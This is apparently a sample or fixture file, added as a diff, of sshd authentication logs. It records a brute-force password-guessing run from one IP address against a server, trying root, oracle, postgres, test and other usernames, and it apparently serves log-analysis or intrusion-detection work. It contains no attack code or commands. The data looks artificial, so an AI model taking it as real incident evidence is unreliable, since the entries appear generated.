@@ -1,0 +1,377 @@
+Dec 26 02:13:00 servidor-web sshd[1168]: Failed password for backup from 185.220.101.47 port 55586 ssh2
+Dec 26 02:13:10 servidor-web sshd[1161]: Invalid user oracle from 185.220.101.47 port 56634
+Dec 26 02:13:11 servidor-web sshd[1163]: Failed password for invalid user oracle from 185.220.101.47 port 61546 ssh2
+Dec 26 02:13:18 servidor-web sshd[1174]: Invalid user test from 185.220.101.47 port 57722
+Dec 26 02:13:18 servidor-web sshd[1177]: Invalid user oracle from 185.220.101.47 port 44267
+Dec 26 02:13:19 servidor-web sshd[1176]: Failed password for invalid user test from 185.220.101.47 port 61894 ssh2
+Dec 26 02:13:19 servidor-web sshd[1183]: Failed password for invalid user oracle from 185.220.101.47 port 33994 ssh2
+Dec 26 02:13:28 servidor-web sshd[1156]: Failed password for root from 185.220.101.47 port 36416 ssh2
+Dec 26 02:13:53 servidor-web sshd[1157]: Failed password for user from 185.220.101.47 port 30967 ssh2
+Dec 26 02:13:57 servidor-web sshd[1165]: Failed password for backup from 185.220.101.47 port 33842 ssh2
+Dec 26 02:14:03 servidor-web sshd[1188]: Failed password for deploy from 185.220.101.47 port 33286 ssh2
+Dec 26 02:14:04 servidor-web sshd[1200]: Invalid user ftpuser from 185.220.101.47 port 45414
+Dec 26 02:14:05 servidor-web sshd[1205]: Failed password for invalid user ftpuser from 185.220.101.47 port 37856 ssh2
+Dec 26 02:14:15 servidor-web sshd[1223]: Failed password for deploy from 185.220.101.47 port 47407 ssh2
+Dec 26 02:14:32 servidor-web sshd[1190]: Invalid user test from 185.220.101.47 port 64807
+Dec 26 02:14:33 servidor-web sshd[1195]: Failed password for invalid user test from 185.220.101.47 port 33727 ssh2
+Dec 26 02:14:36 servidor-web sshd[1217]: Invalid user ftpuser from 185.220.101.47 port 64261
+Dec 26 02:14:37 servidor-web sshd[1210]: Invalid user oracle from 185.220.101.47 port 32604
+Dec 26 02:14:37 servidor-web sshd[1219]: Failed password for invalid user ftpuser from 185.220.101.47 port 47089 ssh2
+Dec 26 02:14:38 servidor-web sshd[1214]: Failed password for invalid user oracle from 185.220.101.47 port 35372 ssh2
+Dec 26 02:14:54 servidor-web sshd[1196]: Failed password for root from 185.220.101.47 port 42178 ssh2
+Dec 26 02:15:00 servidor-web sshd[1239]: Failed password for root from 185.220.101.47 port 60034 ssh2
+Dec 26 02:15:00 servidor-web sshd[1271]: Failed password for user from 185.220.101.47 port 49620 ssh2
+Dec 26 02:15:06 servidor-web sshd[1244]: Invalid user ftpuser from 185.220.101.47 port 34801
+Dec 26 02:15:07 servidor-web sshd[1249]: Failed password for invalid user ftpuser from 185.220.101.47 port 43969 ssh2
+Dec 26 02:15:08 servidor-web sshd[1250]: Invalid user postgres from 185.220.101.47 port 52872
+Dec 26 02:15:09 servidor-web sshd[1253]: Failed password for invalid user postgres from 185.220.101.47 port 46009 ssh2
+Dec 26 02:15:10 servidor-web sshd[1260]: Invalid user postgres from 185.220.101.47 port 58716
+Dec 26 02:15:11 servidor-web sshd[1265]: Failed password for invalid user postgres from 185.220.101.47 port 49825 ssh2
+Dec 26 02:15:42 servidor-web sshd[1227]: Invalid user ubuntu from 185.220.101.47 port 49660
+Dec 26 02:15:43 servidor-web sshd[1234]: Failed password for invalid user ubuntu from 185.220.101.47 port 50720 ssh2
+Dec 26 02:15:56 servidor-web sshd[1274]: Failed password for root from 185.220.101.47 port 38800 ssh2
+Dec 26 02:16:02 servidor-web sshd[1301]: Invalid user postgres from 185.220.101.47 port 30232
+Dec 26 02:16:03 servidor-web sshd[1307]: Failed password for invalid user postgres from 185.220.101.47 port 38573 ssh2
+Dec 26 02:16:07 servidor-web sshd[1323]: Failed password for admin from 185.220.101.47 port 34931 ssh2
+Dec 26 02:16:09 servidor-web sshd[1283]: Failed password for user from 185.220.101.47 port 47848 ssh2
+Dec 26 02:16:10 servidor-web sshd[1312]: Invalid user postgres from 185.220.101.47 port 58956
+Dec 26 02:16:11 servidor-web sshd[1317]: Failed password for invalid user postgres from 185.220.101.47 port 58028 ssh2
+Dec 26 02:16:13 servidor-web sshd[1285]: Invalid user ftpuser from 185.220.101.47 port 52471
+Dec 26 02:16:14 servidor-web sshd[1290]: Failed password for invalid user ftpuser from 185.220.101.47 port 47300 ssh2
+Dec 26 02:16:16 servidor-web sshd[1291]: Invalid user test from 185.220.101.47 port 33329
+Dec 26 02:16:17 servidor-web sshd[1298]: Failed password for invalid user test from 185.220.101.47 port 57759 ssh2
+Dec 26 02:16:56 servidor-web sshd[1280]: Failed password for root from 185.220.101.47 port 37014 ssh2
+Dec 26 02:17:09 servidor-web sshd[1337]: Failed password for user from 185.220.101.47 port 58166 ssh2
+Dec 26 02:17:19 servidor-web sshd[1344]: Failed password for admin from 185.220.101.47 port 53897 ssh2
+Dec 26 02:17:34 servidor-web sshd[1330]: Invalid user ubuntu from 185.220.101.47 port 32361
+Dec 26 02:17:35 servidor-web sshd[1335]: Failed password for invalid user ubuntu from 185.220.101.47 port 54196 ssh2
+Dec 26 02:17:42 servidor-web sshd[1349]: Invalid user oracle from 185.220.101.47 port 36736
+Dec 26 02:17:43 servidor-web sshd[1354]: Failed password for invalid user oracle from 185.220.101.47 port 56632 ssh2
+Dec 26 02:17:56 servidor-web sshd[1369]: Invalid user ubuntu from 185.220.101.47 port 57020
+Dec 26 02:17:57 servidor-web sshd[1346]: Failed password for admin from 185.220.101.47 port 53449 ssh2
+Dec 26 02:17:57 servidor-web sshd[1375]: Failed password for invalid user ubuntu from 185.220.101.47 port 41754 ssh2
+Dec 26 02:17:59 servidor-web sshd[1361]: Invalid user ubuntu from 185.220.101.47 port 45514
+Dec 26 02:17:59 servidor-web sshd[1368]: Failed password for invalid user ubuntu from 185.220.101.47 port 40649 ssh2
+Dec 26 02:18:14 servidor-web sshd[1411]: Invalid user oracle from 185.220.101.47 port 31550
+Dec 26 02:18:15 servidor-web sshd[1415]: Failed password for invalid user oracle from 185.220.101.47 port 42656 ssh2
+Dec 26 02:18:17 servidor-web sshd[1389]: Invalid user oracle from 185.220.101.47 port 40433
+Dec 26 02:18:17 servidor-web sshd[1422]: Failed password for deploy from 185.220.101.47 port 34549 ssh2
+Dec 26 02:18:18 servidor-web sshd[1393]: Failed password for invalid user oracle from 185.220.101.47 port 37084 ssh2
+Dec 26 02:18:22 servidor-web sshd[1426]: Invalid user postgres from 185.220.101.47 port 63384
+Dec 26 02:18:23 servidor-web sshd[1427]: Failed password for invalid user postgres from 185.220.101.47 port 51702 ssh2
+Dec 26 02:18:50 servidor-web sshd[1382]: Failed password for deploy from 185.220.101.47 port 56982 ssh2
+Dec 26 02:18:52 servidor-web sshd[1398]: Invalid user oracle from 185.220.101.47 port 60166
+Dec 26 02:18:53 servidor-web sshd[1405]: Failed password for invalid user oracle from 185.220.101.47 port 50000 ssh2
+Dec 26 02:18:54 servidor-web sshd[1395]: Failed password for admin from 185.220.101.47 port 60847 ssh2
+Dec 26 02:19:04 servidor-web sshd[1446]: Failed password for backup from 185.220.101.47 port 51639 ssh2
+Dec 26 02:19:16 servidor-web sshd[1430]: Invalid user ftpuser from 185.220.101.47 port 32507
+Dec 26 02:19:17 servidor-web sshd[1433]: Failed password for invalid user ftpuser from 185.220.101.47 port 58479 ssh2
+Dec 26 02:19:27 servidor-web sshd[1434]: Failed password for deploy from 185.220.101.47 port 63516 ssh2
+Dec 26 02:19:45 servidor-web sshd[1438]: Failed password for admin from 185.220.101.47 port 58577 ssh2
+Dec 26 02:19:56 servidor-web sshd[1429]: Failed password for root from 185.220.101.47 port 47118 ssh2
+Dec 26 02:19:57 servidor-web sshd[1437]: Failed password for backup from 185.220.101.47 port 42457 ssh2
+Dec 26 02:19:59 servidor-web sshd[1441]: Failed password for user from 185.220.101.47 port 42912 ssh2
+Dec 26 02:20:12 servidor-web sshd[1472]: Invalid user ubuntu from 185.220.101.47 port 57554
+Dec 26 02:20:13 servidor-web sshd[1478]: Failed password for invalid user ubuntu from 185.220.101.47 port 54847 ssh2
+Dec 26 02:20:13 servidor-web sshd[1492]: Invalid user postgres from 185.220.101.47 port 58173
+Dec 26 02:20:14 servidor-web sshd[1496]: Failed password for invalid user postgres from 185.220.101.47 port 51118 ssh2
+Dec 26 02:20:28 servidor-web sshd[1501]: Invalid user test from 185.220.101.47 port 44005
+Dec 26 02:20:29 servidor-web sshd[1508]: Failed password for invalid user test from 185.220.101.47 port 61010 ssh2
+Dec 26 02:20:32 servidor-web sshd[1458]: Invalid user postgres from 185.220.101.47 port 50269
+Dec 26 02:20:33 servidor-web sshd[1461]: Failed password for invalid user postgres from 185.220.101.47 port 56764 ssh2
+Dec 26 02:20:39 servidor-web sshd[1482]: Invalid user ubuntu from 185.220.101.47 port 49723
+Dec 26 02:20:40 servidor-web sshd[1485]: Failed password for invalid user ubuntu from 185.220.101.47 port 30026 ssh2
+Dec 26 02:20:42 servidor-web sshd[1452]: Failed password for deploy from 185.220.101.47 port 38167 ssh2
+Dec 26 02:20:44 servidor-web sshd[1466]: Failed password for backup from 185.220.101.47 port 49376 ssh2
+Dec 26 02:21:12 servidor-web sshd[1547]: Invalid user ftpuser from 185.220.101.47 port 55164
+Dec 26 02:21:13 servidor-web sshd[1549]: Failed password for invalid user ftpuser from 185.220.101.47 port 56191 ssh2
+Dec 26 02:21:14 servidor-web sshd[1532]: Invalid user postgres from 185.220.101.47 port 43050
+Dec 26 02:21:14 servidor-web sshd[1570]: Failed password for backup from 185.220.101.47 port 41526 ssh2
+Dec 26 02:21:15 servidor-web sshd[1533]: Failed password for invalid user postgres from 185.220.101.47 port 31600 ssh2
+Dec 26 02:21:21 servidor-web sshd[1524]: Invalid user ftpuser from 185.220.101.47 port 36120
+Dec 26 02:21:22 servidor-web sshd[1530]: Failed password for invalid user ftpuser from 185.220.101.47 port 45392 ssh2
+Dec 26 02:21:30 servidor-web sshd[1537]: Invalid user oracle from 185.220.101.47 port 34772
+Dec 26 02:21:31 servidor-web sshd[1543]: Failed password for invalid user oracle from 185.220.101.47 port 57160 ssh2
+Dec 26 02:21:41 servidor-web sshd[1556]: Invalid user ubuntu from 185.220.101.47 port 30363
+Dec 26 02:21:42 servidor-web sshd[1511]: Invalid user ubuntu from 185.220.101.47 port 35557
+Dec 26 02:21:42 servidor-web sshd[1563]: Failed password for invalid user ubuntu from 185.220.101.47 port 36985 ssh2
+Dec 26 02:21:43 servidor-web sshd[1517]: Failed password for invalid user ubuntu from 185.220.101.47 port 63780 ssh2
+Dec 26 02:22:04 servidor-web sshd[1627]: Invalid user test from 185.220.101.47 port 48725
+Dec 26 02:22:05 servidor-web sshd[1630]: Failed password for invalid user test from 185.220.101.47 port 47807 ssh2
+Dec 26 02:22:28 servidor-web sshd[1611]: Invalid user test from 185.220.101.47 port 46986
+Dec 26 02:22:29 servidor-web sshd[1575]: Failed password for user from 185.220.101.47 port 33291 ssh2
+Dec 26 02:22:29 servidor-web sshd[1618]: Failed password for invalid user test from 185.220.101.47 port 46203 ssh2
+Dec 26 02:22:39 servidor-web sshd[1602]: Invalid user test from 185.220.101.47 port 63081
+Dec 26 02:22:40 servidor-web sshd[1604]: Failed password for invalid user test from 185.220.101.47 port 59223 ssh2
+Dec 26 02:22:42 servidor-web sshd[1591]: Invalid user test from 185.220.101.47 port 64808
+Dec 26 02:22:43 servidor-web sshd[1598]: Failed password for invalid user test from 185.220.101.47 port 50794 ssh2
+Dec 26 02:22:49 servidor-web sshd[1622]: Invalid user postgres from 185.220.101.47 port 64163
+Dec 26 02:22:50 servidor-web sshd[1625]: Failed password for invalid user postgres from 185.220.101.47 port 45679 ssh2
+Dec 26 02:22:58 servidor-web sshd[1579]: Invalid user oracle from 185.220.101.47 port 37953
+Dec 26 02:22:59 servidor-web sshd[1586]: Failed password for invalid user oracle from 185.220.101.47 port 38738 ssh2
+Dec 26 02:23:04 servidor-web sshd[1648]: Invalid user oracle from 185.220.101.47 port 57188
+Dec 26 02:23:05 servidor-web sshd[1653]: Failed password for invalid user oracle from 185.220.101.47 port 51684 ssh2
+Dec 26 02:23:14 servidor-web sshd[1638]: Invalid user ubuntu from 185.220.101.47 port 55102
+Dec 26 02:23:15 servidor-web sshd[1644]: Failed password for invalid user ubuntu from 185.220.101.47 port 40014 ssh2
+Dec 26 02:23:22 servidor-web sshd[1677]: Failed password for admin from 185.220.101.47 port 49569 ssh2
+Dec 26 02:23:26 servidor-web sshd[1655]: Invalid user test from 185.220.101.47 port 34080
+Dec 26 02:23:27 servidor-web sshd[1659]: Failed password for invalid user test from 185.220.101.47 port 57534 ssh2
+Dec 26 02:23:44 servidor-web sshd[1666]: Invalid user ftpuser from 185.220.101.47 port 31280
+Dec 26 02:23:45 servidor-web sshd[1670]: Failed password for invalid user ftpuser from 185.220.101.47 port 54928 ssh2
+Dec 26 02:23:54 servidor-web sshd[1682]: Failed password for backup from 185.220.101.47 port 57460 ssh2
+Dec 26 02:23:57 servidor-web sshd[1632]: Failed password for deploy from 185.220.101.47 port 35280 ssh2
+Dec 26 02:24:11 servidor-web sshd[1712]: Invalid user test from 185.220.101.47 port 33295
+Dec 26 02:24:12 servidor-web sshd[1715]: Failed password for invalid user test from 185.220.101.47 port 54844 ssh2
+Dec 26 02:24:17 servidor-web sshd[1690]: Invalid user oracle from 185.220.101.47 port 58562
+Dec 26 02:24:18 servidor-web sshd[1694]: Failed password for invalid user oracle from 185.220.101.47 port 31902 ssh2
+Dec 26 02:24:29 servidor-web sshd[1718]: Invalid user oracle from 185.220.101.47 port 51420
+Dec 26 02:24:30 servidor-web sshd[1721]: Failed password for invalid user oracle from 185.220.101.47 port 54846 ssh2
+Dec 26 02:24:36 servidor-web sshd[1707]: Invalid user ftpuser from 185.220.101.47 port 31776
+Dec 26 02:24:37 servidor-web sshd[1709]: Failed password for invalid user ftpuser from 185.220.101.47 port 58089 ssh2
+Dec 26 02:24:42 servidor-web sshd[1700]: Failed password for deploy from 185.220.101.47 port 56497 ssh2
+Dec 26 02:24:51 servidor-web sshd[1686]: Failed password for user from 185.220.101.47 port 44453 ssh2
+Dec 26 02:24:53 servidor-web sshd[1702]: Invalid user ubuntu from 185.220.101.47 port 60630
+Dec 26 02:24:54 servidor-web sshd[1706]: Failed password for invalid user ubuntu from 185.220.101.47 port 31767 ssh2
+Dec 26 02:25:15 servidor-web sshd[1749]: Failed password for admin from 185.220.101.47 port 43065 ssh2
+Dec 26 02:25:16 servidor-web sshd[1725]: Failed password for backup from 185.220.101.47 port 35367 ssh2
+Dec 26 02:25:30 servidor-web sshd[1756]: Invalid user ubuntu from 185.220.101.47 port 37496
+Dec 26 02:25:31 servidor-web sshd[1760]: Failed password for invalid user ubuntu from 185.220.101.47 port 44284 ssh2
+Dec 26 02:25:39 servidor-web sshd[1751]: Failed password for admin from 185.220.101.47 port 39986 ssh2
+Dec 26 02:25:41 servidor-web sshd[1735]: Invalid user oracle from 185.220.101.47 port 34496
+Dec 26 02:25:42 servidor-web sshd[1742]: Failed password for invalid user oracle from 185.220.101.47 port 32638 ssh2
+Dec 26 02:25:47 servidor-web sshd[1728]: Failed password for admin from 185.220.101.47 port 33413 ssh2
+Dec 26 02:25:49 servidor-web sshd[1762]: Invalid user postgres from 185.220.101.47 port 54175
+Dec 26 02:25:50 servidor-web sshd[1769]: Failed password for invalid user postgres from 185.220.101.47 port 37506 ssh2
+Dec 26 02:26:19 servidor-web sshd[1774]: Invalid user ubuntu from 185.220.101.47 port 37084
+Dec 26 02:26:20 servidor-web sshd[1777]: Failed password for invalid user ubuntu from 185.220.101.47 port 31682 ssh2
+Dec 26 02:26:27 servidor-web sshd[1801]: Failed password for user from 185.220.101.47 port 54285 ssh2
+Dec 26 02:26:41 servidor-web sshd[1802]: Failed password for user from 185.220.101.47 port 52362 ssh2
+Dec 26 02:26:43 servidor-web sshd[1781]: Invalid user ftpuser from 185.220.101.47 port 54596
+Dec 26 02:26:44 servidor-web sshd[1782]: Failed password for invalid user ftpuser from 185.220.101.47 port 42997 ssh2
+Dec 26 02:26:44 servidor-web sshd[1783]: Invalid user ftpuser from 185.220.101.47 port 45915
+Dec 26 02:26:45 servidor-web sshd[1790]: Failed password for invalid user ftpuser from 185.220.101.47 port 49764 ssh2
+Dec 26 02:26:51 servidor-web sshd[1797]: Invalid user ftpuser from 185.220.101.47 port 37933
+Dec 26 02:26:52 servidor-web sshd[1800]: Failed password for invalid user ftpuser from 185.220.101.47 port 32691 ssh2
+Dec 26 02:26:52 servidor-web sshd[1803]: Failed password for backup from 185.220.101.47 port 62125 ssh2
+Dec 26 02:27:11 servidor-web sshd[1857]: Failed password for deploy from 185.220.101.47 port 61952 ssh2
+Dec 26 02:27:17 servidor-web sshd[1839]: Invalid user ftpuser from 185.220.101.47 port 51122
+Dec 26 02:27:17 servidor-web sshd[1848]: Failed password for root from 185.220.101.47 port 59543 ssh2
+Dec 26 02:27:18 servidor-web sshd[1846]: Failed password for invalid user ftpuser from 185.220.101.47 port 46088 ssh2
+Dec 26 02:27:23 servidor-web sshd[1809]: Failed password for backup from 185.220.101.47 port 60129 ssh2
+Dec 26 02:27:27 servidor-web sshd[1815]: Invalid user ubuntu from 185.220.101.47 port 41543
+Dec 26 02:27:28 servidor-web sshd[1821]: Failed password for invalid user ubuntu from 185.220.101.47 port 64193 ssh2
+Dec 26 02:27:36 servidor-web sshd[1851]: Invalid user test from 185.220.101.47 port 54837
+Dec 26 02:27:37 servidor-web sshd[1855]: Failed password for invalid user test from 185.220.101.47 port 31880 ssh2
+Dec 26 02:27:39 servidor-web sshd[1825]: Invalid user postgres from 185.220.101.47 port 61686
+Dec 26 02:27:40 servidor-web sshd[1832]: Failed password for invalid user postgres from 185.220.101.47 port 58545 ssh2
+Dec 26 02:28:05 servidor-web sshd[1876]: Invalid user oracle from 185.220.101.47 port 45817
+Dec 26 02:28:06 servidor-web sshd[1880]: Failed password for invalid user oracle from 185.220.101.47 port 56635 ssh2
+Dec 26 02:28:14 servidor-web sshd[1897]: Invalid user postgres from 185.220.101.47 port 56502
+Dec 26 02:28:15 servidor-web sshd[1900]: Failed password for invalid user postgres from 185.220.101.47 port 45945 ssh2
+Dec 26 02:28:23 servidor-web sshd[1905]: Invalid user ftpuser from 185.220.101.47 port 61015
+Dec 26 02:28:24 servidor-web sshd[1908]: Failed password for invalid user ftpuser from 185.220.101.47 port 64794 ssh2
+Dec 26 02:28:41 servidor-web sshd[1890]: Invalid user test from 185.220.101.47 port 62166
+Dec 26 02:28:42 servidor-web sshd[1891]: Failed password for invalid user test from 185.220.101.47 port 31130 ssh2
+Dec 26 02:28:48 servidor-web sshd[1886]: Failed password for user from 185.220.101.47 port 45749 ssh2
+Dec 26 02:28:51 servidor-web sshd[1860]: Failed password for deploy from 185.220.101.47 port 46931 ssh2
+Dec 26 02:28:56 servidor-web sshd[1865]: Invalid user postgres from 185.220.101.47 port 48105
+Dec 26 02:28:57 servidor-web sshd[1870]: Failed password for invalid user postgres from 185.220.101.47 port 30665 ssh2
+Dec 26 02:29:03 servidor-web sshd[1952]: Failed password for admin from 185.220.101.47 port 49145 ssh2
+Dec 26 02:29:06 servidor-web sshd[1934]: Invalid user postgres from 185.220.101.47 port 42721
+Dec 26 02:29:07 servidor-web sshd[1937]: Failed password for invalid user postgres from 185.220.101.47 port 44908 ssh2
+Dec 26 02:29:17 servidor-web sshd[1914]: Invalid user test from 185.220.101.47 port 50094
+Dec 26 02:29:18 servidor-web sshd[1915]: Failed password for invalid user test from 185.220.101.47 port 45108 ssh2
+Dec 26 02:29:19 servidor-web sshd[1943]: Invalid user ubuntu from 185.220.101.47 port 30927
+Dec 26 02:29:20 servidor-web sshd[1921]: Invalid user oracle from 185.220.101.47 port 37835
+Dec 26 02:29:20 servidor-web sshd[1946]: Failed password for invalid user ubuntu from 185.220.101.47 port 38295 ssh2
+Dec 26 02:29:21 servidor-web sshd[1923]: Failed password for invalid user oracle from 185.220.101.47 port 42133 ssh2
+Dec 26 02:29:47 servidor-web sshd[1911]: Failed password for backup from 185.220.101.47 port 51678 ssh2
+Dec 26 02:29:47 servidor-web sshd[1926]: Invalid user oracle from 185.220.101.47 port 61732
+Dec 26 02:29:48 servidor-web sshd[1931]: Failed password for invalid user oracle from 185.220.101.47 port 64382 ssh2
+Dec 26 02:30:16 servidor-web sshd[1965]: Failed password for admin from 185.220.101.47 port 61308 ssh2
+Dec 26 02:30:19 servidor-web sshd[1977]: Invalid user ftpuser from 185.220.101.47 port 35582
+Dec 26 02:30:20 servidor-web sshd[1982]: Failed password for invalid user ftpuser from 185.220.101.47 port 37762 ssh2
+Dec 26 02:30:25 servidor-web sshd[1966]: Failed password for root from 185.220.101.47 port 62227 ssh2
+Dec 26 02:30:30 servidor-web sshd[1962]: Invalid user postgres from 185.220.101.47 port 61373
+Dec 26 02:30:31 servidor-web sshd[1964]: Failed password for invalid user postgres from 185.220.101.47 port 52328 ssh2
+Dec 26 02:30:38 servidor-web sshd[1989]: Failed password for backup from 185.220.101.47 port 44790 ssh2
+Dec 26 02:30:40 servidor-web sshd[1953]: Invalid user ubuntu from 185.220.101.47 port 62170
+Dec 26 02:30:40 servidor-web sshd[1968]: Invalid user ftpuser from 185.220.101.47 port 33513
+Dec 26 02:30:41 servidor-web sshd[1958]: Failed password for invalid user ubuntu from 185.220.101.47 port 30803 ssh2
+Dec 26 02:30:41 servidor-web sshd[1975]: Failed password for invalid user ftpuser from 185.220.101.47 port 39777 ssh2
+Dec 26 02:31:04 servidor-web sshd[2012]: Failed password for user from 185.220.101.47 port 40258 ssh2
+Dec 26 02:31:14 servidor-web sshd[2021]: Failed password for admin from 185.220.101.47 port 48881 ssh2
+Dec 26 02:31:16 servidor-web sshd[2009]: Invalid user oracle from 185.220.101.47 port 35320
+Dec 26 02:31:17 servidor-web sshd[2011]: Failed password for invalid user oracle from 185.220.101.47 port 45719 ssh2
+Dec 26 02:31:24 servidor-web sshd[1993]: Failed password for user from 185.220.101.47 port 59524 ssh2
+Dec 26 02:31:28 servidor-web sshd[2015]: Failed password for backup from 185.220.101.47 port 60796 ssh2
+Dec 26 02:31:48 servidor-web sshd[2007]: Failed password for root from 185.220.101.47 port 43617 ssh2
+Dec 26 02:31:55 servidor-web sshd[1996]: Invalid user postgres from 185.220.101.47 port 58103
+Dec 26 02:31:56 servidor-web sshd[2001]: Failed password for invalid user postgres from 185.220.101.47 port 33947 ssh2
+Dec 26 02:32:10 servidor-web sshd[2043]: Failed password for admin from 185.220.101.47 port 50159 ssh2
+Dec 26 02:32:28 servidor-web sshd[2064]: Invalid user test from 185.220.101.47 port 35271
+Dec 26 02:32:29 servidor-web sshd[2068]: Failed password for invalid user test from 185.220.101.47 port 32612 ssh2
+Dec 26 02:32:41 servidor-web sshd[2037]: Invalid user oracle from 185.220.101.47 port 39764
+Dec 26 02:32:42 servidor-web sshd[2029]: Invalid user ftpuser from 185.220.101.47 port 42964
+Dec 26 02:32:42 servidor-web sshd[2038]: Failed password for invalid user oracle from 185.220.101.47 port 39321 ssh2
+Dec 26 02:32:43 servidor-web sshd[2034]: Failed password for invalid user ftpuser from 185.220.101.47 port 37521 ssh2
+Dec 26 02:32:44 servidor-web sshd[2022]: Invalid user postgres from 185.220.101.47 port 59755
+Dec 26 02:32:44 servidor-web sshd[2054]: Invalid user postgres from 185.220.101.47 port 56378
+Dec 26 02:32:45 servidor-web sshd[2025]: Failed password for invalid user postgres from 185.220.101.47 port 45297 ssh2
+Dec 26 02:32:45 servidor-web sshd[2059]: Failed password for invalid user postgres from 185.220.101.47 port 62798 ssh2
+Dec 26 02:32:58 servidor-web sshd[2047]: Invalid user ftpuser from 185.220.101.47 port 48914
+Dec 26 02:32:59 servidor-web sshd[2051]: Failed password for invalid user ftpuser from 185.220.101.47 port 38149 ssh2
+Dec 26 02:33:14 servidor-web sshd[2076]: Failed password for root from 185.220.101.47 port 31359 ssh2
+Dec 26 02:33:22 servidor-web sshd[2100]: Invalid user test from 185.220.101.47 port 56761
+Dec 26 02:33:23 servidor-web sshd[2106]: Failed password for invalid user test from 185.220.101.47 port 51040 ssh2
+Dec 26 02:33:36 servidor-web sshd[2083]: Invalid user postgres from 185.220.101.47 port 32636
+Dec 26 02:33:37 servidor-web sshd[2087]: Failed password for invalid user postgres from 185.220.101.47 port 41481 ssh2
+Dec 26 02:33:37 servidor-web sshd[2096]: Invalid user ubuntu from 185.220.101.47 port 58566
+Dec 26 02:33:38 servidor-web sshd[2069]: Failed password for deploy from 185.220.101.47 port 46408 ssh2
+Dec 26 02:33:38 servidor-web sshd[2097]: Failed password for invalid user ubuntu from 185.220.101.47 port 62225 ssh2
+Dec 26 02:33:41 servidor-web sshd[2090]: Failed password for user from 185.220.101.47 port 58981 ssh2
+Dec 26 02:33:54 servidor-web sshd[2109]: Failed password for root from 185.220.101.47 port 40539 ssh2
+Dec 26 02:34:20 servidor-web sshd[2119]: Failed password for root from 185.220.101.47 port 46541 ssh2
+Dec 26 02:34:29 servidor-web sshd[2133]: Failed password for user from 185.220.101.47 port 57082 ssh2
+Dec 26 02:34:33 servidor-web sshd[2138]: Invalid user oracle from 185.220.101.47 port 53709
+Dec 26 02:34:34 servidor-web sshd[2144]: Failed password for invalid user oracle from 185.220.101.47 port 62669 ssh2
+Dec 26 02:34:44 servidor-web sshd[2112]: Failed password for backup from 185.220.101.47 port 62471 ssh2
+Dec 26 02:34:49 servidor-web sshd[2126]: Failed password for root from 185.220.101.47 port 56488 ssh2
+Dec 26 02:34:52 servidor-web sshd[2116]: Failed password for backup from 185.220.101.47 port 32404 ssh2
+Dec 26 02:34:52 servidor-web sshd[2132]: Failed password for user from 185.220.101.47 port 30075 ssh2
+Dec 26 02:35:19 servidor-web sshd[2167]: Invalid user ubuntu from 185.220.101.47 port 30896
+Dec 26 02:35:20 servidor-web sshd[2168]: Failed password for invalid user ubuntu from 185.220.101.47 port 56738 ssh2
+Dec 26 02:35:30 servidor-web sshd[2191]: Invalid user test from 185.220.101.47 port 45973
+Dec 26 02:35:31 servidor-web sshd[2183]: Invalid user ubuntu from 185.220.101.47 port 49127
+Dec 26 02:35:31 servidor-web sshd[2195]: Failed password for invalid user test from 185.220.101.47 port 39479 ssh2
+Dec 26 02:35:32 servidor-web sshd[2187]: Failed password for invalid user ubuntu from 185.220.101.47 port 47919 ssh2
+Dec 26 02:35:40 servidor-web sshd[2162]: Failed password for admin from 185.220.101.47 port 45682 ssh2
+Dec 26 02:35:48 servidor-web sshd[2146]: Invalid user test from 185.220.101.47 port 33382
+Dec 26 02:35:49 servidor-web sshd[2151]: Failed password for invalid user test from 185.220.101.47 port 47501 ssh2
+Dec 26 02:35:53 servidor-web sshd[2172]: Invalid user oracle from 185.220.101.47 port 37435
+Dec 26 02:35:54 servidor-web sshd[2178]: Failed password for invalid user oracle from 185.220.101.47 port 37698 ssh2
+Dec 26 02:35:59 servidor-web sshd[2155]: Invalid user ubuntu from 185.220.101.47 port 48876
+Dec 26 02:35:59 servidor-web sshd[2156]: Failed password for invalid user ubuntu from 185.220.101.47 port 61766 ssh2
+Dec 26 02:36:17 servidor-web sshd[2211]: Failed password for root from 185.220.101.47 port 57193 ssh2
+Dec 26 02:36:17 servidor-web sshd[2214]: Failed password for user from 185.220.101.47 port 30168 ssh2
+Dec 26 02:36:30 servidor-web sshd[2228]: Failed password for user from 185.220.101.47 port 52618 ssh2
+Dec 26 02:36:48 servidor-web sshd[2232]: Failed password for user from 185.220.101.47 port 54720 ssh2
+Dec 26 02:36:53 servidor-web sshd[2221]: Invalid user postgres from 185.220.101.47 port 62089
+Dec 26 02:36:54 servidor-web sshd[2225]: Failed password for invalid user postgres from 185.220.101.47 port 39738 ssh2
+Dec 26 02:36:55 servidor-web sshd[2238]: Failed password for deploy from 185.220.101.47 port 42363 ssh2
+Dec 26 02:36:58 servidor-web sshd[2201]: Invalid user oracle from 185.220.101.47 port 63308
+Dec 26 02:36:59 servidor-web sshd[2208]: Failed password for invalid user oracle from 185.220.101.47 port 38946 ssh2
+Dec 26 02:37:06 servidor-web sshd[2267]: Invalid user test from 185.220.101.47 port 64468
+Dec 26 02:37:07 servidor-web sshd[2273]: Failed password for invalid user test from 185.220.101.47 port 31005 ssh2
+Dec 26 02:37:08 servidor-web sshd[2256]: Failed password for admin from 185.220.101.47 port 62918 ssh2
+Dec 26 02:37:24 servidor-web sshd[2251]: Failed password for backup from 185.220.101.47 port 39968 ssh2
+Dec 26 02:37:26 servidor-web sshd[2274]: Invalid user ubuntu from 185.220.101.47 port 40116
+Dec 26 02:37:27 servidor-web sshd[2281]: Failed password for invalid user ubuntu from 185.220.101.47 port 60768 ssh2
+Dec 26 02:37:36 servidor-web sshd[2240]: Invalid user oracle from 185.220.101.47 port 55098
+Dec 26 02:37:37 servidor-web sshd[2241]: Failed password for invalid user oracle from 185.220.101.47 port 56920 ssh2
+Dec 26 02:37:47 servidor-web sshd[2247]: Failed password for deploy from 185.220.101.47 port 60996 ssh2
+Dec 26 02:37:55 servidor-web sshd[2263]: Failed password for deploy from 185.220.101.47 port 36577 ssh2
+Dec 26 02:38:02 servidor-web sshd[2307]: Failed password for user from 185.220.101.47 port 34484 ssh2
+Dec 26 02:38:14 servidor-web sshd[2311]: Invalid user postgres from 185.220.101.47 port 35923
+Dec 26 02:38:15 servidor-web sshd[2318]: Failed password for invalid user postgres from 185.220.101.47 port 36451 ssh2
+Dec 26 02:38:21 servidor-web sshd[2287]: Invalid user postgres from 185.220.101.47 port 56049
+Dec 26 02:38:22 servidor-web sshd[2294]: Failed password for invalid user postgres from 185.220.101.47 port 35263 ssh2
+Dec 26 02:38:28 servidor-web sshd[2324]: Failed password for root from 185.220.101.47 port 40902 ssh2
